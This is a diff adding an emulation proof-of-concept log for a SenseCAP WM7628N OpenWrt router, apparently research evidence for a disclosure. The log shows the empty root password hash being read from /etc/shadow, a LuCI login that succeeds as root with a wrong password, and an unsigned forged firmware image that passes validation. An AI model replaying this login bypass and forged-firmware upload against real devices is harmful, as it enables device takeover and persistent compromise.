@@ -1,0 +1,71 @@
+# B06-27 SenseCAP WM7628N (OpenWrt 21.02.0, mipsel/musl) - full-system QEMU: qemu-system-mipsel -M malta, kernel vmlinux-4.19.0-21-4kc-malta
+# run 2026-12-28 16:48:49  boot_outcome=ReachOK  arch=mipsel  boot_s=19.077  guest :80 -> 127.0.0.1:38249   (driver: poc/emu_poc.py, raw log: poc/emu_log.json)
+# (guest) = command typed on the emulated device's serial console;  (http) = request sent to the forwarded port
+
+## device facts (vendor rootfs as shipped, booted in QEMU)
+(guest) $ ls -l /usr/bin/ucert 2>&1
+ls: /usr/bin/ucert: No such file or directory
+
+(guest) $ grep -rn REQUIRE_IMAGE_SIGNATURE /lib /etc /sbin 2>/dev/null
+/lib/upgrade/fwtool.sh:5:		if [ "$REQUIRE_IMAGE_SIGNATURE" = 1 ]; then
+/lib/upgrade/fwtool.sh:14:		[ "$REQUIRE_IMAGE_SIGNATURE" = 1 -a "$FORCE" != 1 ] && {
+/lib/upgrade/fwtool.sh:17:		[ "$REQUIRE_IMAGE_SIGNATURE" = 1 ] && return 1
+(guest) $ head -1 /etc/shadow
+root:::0:99999:7:::
+
+## authentication over HTTP (no credentials known)
+# control: an unknown user name is rejected
+(http) POST /cgi-bin/luci    luci_username=nosuchuser&luci_password=wrong-4a76c3b4
+HTTP/1.1 403 Forbidden
+X-LuCI-Login-Required: yes
+# root with an arbitrary WRONG password (factory root hash is empty -> LuCI checkpasswd() returns true)
+(http) POST /cgi-bin/luci    luci_username=root&luci_password=wrong-4a76c3b4
+HTTP/1.1 302 Found
+sysauth=4ba88af3cea004797061c60b521905ea; path=/cgi-bin/luci/; SameSite=Strict; HttpOnly
+Location: /cgi-bin/luci/
+
+## forged image with NO signature (forged_nosig.bin, 4365 bytes) uploaded like the LuCI page does (flash.js:191)
+(http) POST /cgi-bin/cgi-upload    sessionid=<sid>, filename=/tmp/firmware.bin, filedata=forged_nosig.bin (4365 bytes)
+HTTP/1.1 200 OK
+{
+	"size": 4365,
+	"checksum": "f1471b0e0b24e5677be5821fa5cf5060",
+	"sha256sum": "bd4e0b68a14cd3c579cac1a13184a7a92eca13d50198f83f50f36e0d9e6723dd"
+}
+
+
+(guest) $ sha256sum /tmp/firmware.bin
+bd4e0b68a14cd3c579cac1a13184a7a92eca13d50198f83f50f36e0d9e6723dd  /tmp/firmware.bin
+(guest) $ rm -f /tmp/x.ucert; fwtool -q -s /tmp/x.ucert /tmp/firmware.bin; echo rc=$?
+fwtool_-s_rc=1        # rc=1: the vendor fwtool finds no signature block
+
+## /usr/libexec/validate_firmware_image on the unsigned file (as booted on Malta: no /tmp/sysinfo/board_name)
+(guest) $ /usr/libexec/validate_firmware_image /tmp/firmware.bin; echo validate_rc=$?
+cat: can't open '/tmp/sysinfo/board_name': No such file or directory
+{
+	"tests": {
+		"fwtool_signature": true,
+		"fwtool_device_match": false
+	},
+	"valid": false,
+	"forceable": true,
+	"allow_backup": true
+}
+validate_rc=0
+
+## emulation setup: the Malta machine has no MT7628 device tree, so the board name the real device derives at boot
+## (/etc/board.d/02_network:88) is written by hand, then the same check is repeated
+(guest) $ mkdir -p /tmp/sysinfo; echo sensecap,wm7628n > /tmp/sysinfo/board_name; cat /tmp/sysinfo/board_name
+
+sensecap,wm7628n
+(guest) $ /usr/libexec/validate_firmware_image /tmp/firmware.bin; echo validate_rc=$?
+{
+	"tests": {
+		"fwtool_signature": true,
+		"fwtool_device_match": true
+	},
+	"valid": true,
+	"forceable": true,
+	"allow_backup": true
+}
+validate_rc=0
